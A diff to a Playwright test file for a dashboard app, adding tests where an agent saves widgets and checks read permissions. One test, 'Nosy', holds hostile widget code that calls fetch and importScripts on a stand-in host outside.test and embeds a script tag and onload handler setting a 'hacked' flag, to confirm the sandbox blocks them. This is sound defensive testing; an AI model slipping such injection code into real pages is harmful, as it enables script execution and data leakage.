@@ -55,7 +55,7 @@ async function openInsights(page: Page, info: TestInfo) {
   await openPlace(page, 'Insights');
   const panel = page.getByRole('region', { name: 'Insights' });
   const click = (name: string) => panel.getByRole('button', { name, exact: true }).click();
-  return { panel, click, calls, dashboards };
+  return { panel, click, calls, dashboards, workspace };
 }
 
 test('a custom source becomes a reusable widget only after query approval', async ({ page }, info) => {
@@ -132,10 +132,8 @@ test('import a vendor description and connect without changing the app', async (
   await click('Back');
   await click('Add widget');
   await click('Use connection');
-  await panel.getByRole('button', { name: /Available items/ }).click();
-  await click('Save widget');
   expect(calls).toEqual(['/status']);
-  await click('Allow query');
+  await click('Add Available items');
   await expect(panel.getByRole('cell', { name: '21' })).toBeVisible();
   expect(calls).toEqual(['/status', '/stores/north']);
   await click('Data connections');
@@ -146,4 +144,98 @@ test('import a vendor description and connect without changing the app', async (
   await click('Back');
   await expect(panel.getByRole('button', { name: 'Review query' })).toBeVisible();
   await expect(panel.getByRole('table')).toHaveCount(0);
+});
+
+test('an agent fills the dashboard once the person lets it read', async ({ page }, info) => {
+  const { panel, click, dashboards, workspace } = await openInsights(page, info);
+  await click('Any web address');
+  await panel.getByLabel('Connection name').fill('Storefront');
+  await panel.getByLabel('Server address').fill('https://metrics.example.test');
+  await expect(panel.getByRole('checkbox', { name: /Agents in this workspace may read/ })).toBeChecked();
+  await click('Test and save');
+  await expect(panel.getByText('Agents here can read Storefront.')).toBeVisible();
+  const [{ id }] = await dashboards.connections();
+  const outside: string[] = [];
+  page.on('request', (request) => { if (request.url().includes('outside.test')) outside.push(request.url()); });
+
+  // What the agent's tool calls. The open page shows it without a reload.
+  const base = { query: '/metrics', everyMinutes: 5, shape: { rows: 'samples', columns: { count: 'count' } } };
+  const draw = (code: string) => ({ kind: 'code' as const, code });
+  await dashboards.agentSaveWidget(workspace, id, {
+    ...base, title: 'Orders drawn freely', about: 'Below 5 is bad.',
+    draw: draw('return `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 ${width} ${height}">${rows.map((r, i) => `<rect x="${i * 40}" width="30" height="${r.count * 5}" fill="${colors.accent}"/>`).join("")}</svg>`'),
+  });
+  const free = panel.getByRole('article', { name: 'Orders drawn freely' });
+  await expect(free.getByText('Below 5 is bad.')).toBeVisible();
+  const picture = free.getByRole('img', { name: 'Orders drawn freely' });
+  await expect.poll(() => picture.evaluate((img: HTMLImageElement) => img.naturalWidth)).toBeGreaterThan(0);
+
+  await expect(free.getByRole('button', { name: 'Discuss in chat' })).toBeVisible();
+  await dashboards.agentSaveWidget(workspace, id, { ...base, title: 'Never ends', draw: draw('for (;;) {}') });
+  await dashboards.agentSaveWidget(workspace, id, { ...base, title: 'Pretends', draw: draw('postMessage("ready"); return "<svg/>"') });
+  await dashboards.agentSaveWidget(workspace, id, {
+    ...base, title: 'Nosy',
+    draw: draw('fetch("https://outside.test/fetch"); try { importScripts("https://outside.test/import"); } catch {} return `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 9 9" onload="parent.hacked=1"><image href="https://outside.test/image" width="9" height="9"/><script>top.hacked = 1</script></svg>`'),
+  });
+  await expect(panel.getByRole('article', { name: 'Never ends' }).getByRole('alert')).toContainText('longer than a second');
+  await expect(panel.getByRole('article', { name: 'Pretends' }).getByRole('alert')).toContainText('gave nothing back');
+  await expect(panel.getByRole('article', { name: 'Nosy' }).getByRole('img')).toBeVisible();
+  expect(outside).toEqual([]);
+  expect(await page.evaluate(() => 'hacked' in window)).toBe(false);
+
+  await click('Data connections');
+  await panel.getByRole('switch', { name: 'Agents here may read Storefront' }).click();
+  await click('Back');
+  await expect(panel.getByRole('button', { name: 'Review query' })).toHaveCount(4);
+  await expect(dashboards.agentQuery(workspace, id, '/metrics', 24)).rejects.toThrow('has not let agents');
+});
+
+test('changing columns on an existing agent widget updates the open table for the same query', async ({ page }, info) => {
+  const { panel, click, dashboards, workspace } = await openInsights(page, info);
+  await click('Any web address');
+  await panel.getByLabel('Server address').fill('https://metrics.example.test');
+  await panel.getByLabel(/Agents in this workspace may read/).check();
+  await click('Test and save');
+  await expect(panel.getByText(/Agents here can read/)).toBeVisible();
+  const [{ id }] = await dashboards.connections();
+  const table = (column: string) => ({
+    title: 'Website activity',
+    about: 'Daily counts',
+    query: '/metrics',
+    everyMinutes: 15,
+    shape: { rows: 'samples', columns: { [column]: 'count' } },
+    draw: { kind: 'table' as const },
+  });
+  const { widget } = await dashboards.agentSaveWidget(workspace, id, table('events'));
+  await expect(panel.getByRole('columnheader', { name: 'events' })).toBeVisible({ timeout: 10000 });
+  // The source decides the period, so the page offers no time range until a widget follows it.
+  await expect(panel.getByRole('combobox', { name: 'Time range' })).toHaveCount(0);
+  const ranged = { ...table('recent'), title: 'Recent activity', query: '/metrics?from=$since' };
+  await dashboards.agentSaveWidget(workspace, id, ranged);
+  await expect(panel.getByRole('combobox', { name: 'Time range' })).toBeVisible({ timeout: 10000 });
+  await expect(panel.getByRole('article', { name: 'Website activity' })).toContainText('Ignores the time range');
+  const recent = panel.getByRole('article', { name: 'Recent activity' });
+  await expect(recent.getByRole('table')).toBeVisible();
+  await expect(recent).not.toContainText('Ignores the time range');
+  await dashboards.agentSaveWidget(workspace, id, table('clicks'), widget.id);
+  await expect(panel.getByRole('columnheader', { name: 'clicks' })).toBeVisible({ timeout: 10000 });
+  await expect(panel.getByRole('columnheader', { name: 'events' })).toHaveCount(0);
+  await expect(panel.getByRole('article', { name: 'Website activity' }).getByRole('cell', { name: '21' })).toBeVisible();
+});
+
+test('a vendor whose queries might change something is not offered to agents', async ({ page }, info) => {
+  const { panel, click, dashboards } = await openInsights(page, info);
+  await dashboards.saveVendor({
+    id: 'ledger', name: 'Ledger', description: 'Orders', addresses: [{ id: 'main', label: 'Main', origin: 'https://ledger.example.test' }],
+    fields: [], signIn: { kind: 'none' }, language: 'text', request: { path: '/query', body: { q: { $: 'query' } } }, test: 'select 1', starters: [],
+  });
+  await page.reload();
+  await click('Data connections');
+  await click('Connect Ledger');
+  await expect(panel.getByLabel('Connection name')).toBeVisible();
+  await expect(panel.getByLabel(/Agents in this workspace may read/)).toHaveCount(0);
+  await click('Test and save');
+  await expect(panel.getByRole('button', { name: 'Disconnect' })).toBeVisible();
+  await expect(panel.getByRole('switch')).toHaveCount(0);
+  expect(await dashboards.connections()).toHaveLength(1);
 });
